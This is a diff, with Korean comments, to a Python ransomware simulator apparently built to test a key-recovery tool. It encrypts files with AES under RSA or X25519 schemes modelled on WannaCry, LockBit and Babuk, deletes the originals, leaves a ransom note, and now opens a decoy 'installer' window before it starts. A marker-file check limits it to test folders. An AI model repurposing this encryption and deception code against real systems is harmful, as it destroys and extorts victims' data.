@@ -3,7 +3,8 @@
 WannaCry 처럼: 먼저 이 기계용 RSA-2048 키 쌍을 만들고 (개인키는 DER 로 메모리에) · 둘러본 뒤 ·
 폴더의 파일을 AES-256-CBC (파일마다 IV 를 앞에) 로 잠그고 .locked 를 붙인 뒤 원본을 지우고 몸값 글을 남김.
 열쇠는 메모리에만 둠 (rescue 의 감시가 멈추고 뜬 메모리에서 찾아내는지 시험). 파일마다 잠깐 쉼.
-  fake_ransom.py <폴더> [포트] [--no-rsa] [--part] [--ecc]
+  fake_ransom.py <폴더> [포트] [--no-rsa] [--part] [--ecc] [--gui]
+    --gui: 가짜 화면 (X11 창) 을 띄운 채 키를 만들고 4 초 뒤 잠그기 시작 (정상 앱인 척) · --lazy: 미리 훑지 않음
     --no-rsa: 키 쌍 없이 바로 잠금 (AES 만) · --part: 앞 4 KB 만 제자리에서 잠금 (LockBit 꼴)
     --ecc: RSA 대신 X25519 — 시작할 때 세션 키 쌍 (libsodium 처럼 다듬지 않은 개인키) · 파일마다 일회용 키 쌍,
            파일 키 = SHA-256(X25519(일회용 개인키, 공격자 공개키)) · 일회용 공개키를 파일 끝에 (Babuk · LockBit 꼴)
@@ -53,6 +54,31 @@ root, port = args[0], int(args[1]) if len(args) > 1 else 0
 if not os.path.exists(os.path.join(root, 'RESCUE-TEST-ONLY')):
     sys.exit('표식이 없는 폴더는 건드리지 않음')
 conn = socket.create_connection(('127.0.0.1', port)) if port else None      # 통신 흉내
+if '--gui' in sys.argv and os.environ.get('DISPLAY'):           # 가짜 화면 (설치 프로그램 · 업데이트 화면 흉내) — X11 창을 띄움
+    import ctypes
+    x11 = ctypes.CDLL('libX11.so.6')
+    x11.XOpenDisplay.restype = ctypes.c_void_p
+    x11.XDefaultRootWindow.argtypes = [ctypes.c_void_p]
+    x11.XDefaultRootWindow.restype = ctypes.c_ulong
+    x11.XCreateSimpleWindow.argtypes = [ctypes.c_void_p, ctypes.c_ulong] + [ctypes.c_int] * 2 + [ctypes.c_uint] * 3 + [ctypes.c_ulong] * 2
+    x11.XCreateSimpleWindow.restype = ctypes.c_ulong
+    x11.XMapWindow.argtypes = [ctypes.c_void_p, ctypes.c_ulong]
+    x11.XFlush.argtypes = [ctypes.c_void_p]
+    dpy = x11.XOpenDisplay(None)
+    if dpy:
+        win = x11.XCreateSimpleWindow(dpy, x11.XDefaultRootWindow(dpy), 0, 0, 400, 200, 0, 0, 0xffffff)
+        x11.XMapWindow(dpy, win)
+        x11.XFlush(dpy)
+
+
+def discover():
+    """둘러봄 — 잠글 폴더를 미리 훑고 (목록 읽기) 잠깐 쉼 · --gui 면 화면 뒤에서 더 오래 기다림"""
+    if '--lazy' not in sys.argv:                 # --lazy: 미리 훑지 않고 잠그면서 찾음
+        for d, dirs, names in os.walk(root):
+            pass
+    time.sleep(4.0 if '--gui' in sys.argv else 2.5)
+
+
 ecc = next((a.split('=', 1)[1] if '=' in a else 'x25519' for a in sys.argv if a.startswith('--ecc')), '')
 if ecc:
     if ecc == 'ed25519':
@@ -82,12 +108,12 @@ if ecc:
         session_sk = os.urandom(32)                # 다듬지 않은 채 저장 (crypto_box_keypair 처럼)
         session_pk = x25519(session_sk, NINE)
         held = session_sk + session_pk
-    time.sleep(2.5)
+    discover()
 elif '--no-rsa' not in sys.argv:
     from Crypto.PublicKey import RSA
     pair = RSA.generate(2048)
     held = pair.export_key('DER')              # 개인키가 메모리에 (CryptoAPI 의 PRIVATEKEYBLOB 처럼)
-    time.sleep(2.5)                            # 둘러봄 (드라이브 · 공유 폴더 찾기)
+    discover()                                 # 둘러봄 (드라이브 · 공유 폴더 찾기)
 key = os.urandom(32)
 handle = AES.new(key, AES.MODE_ECB)          # 키 핸들을 끝까지 쥠 (CryptoAPI 의 HCRYPTKEY 처럼)
 for d, dirs, names in os.walk(root):
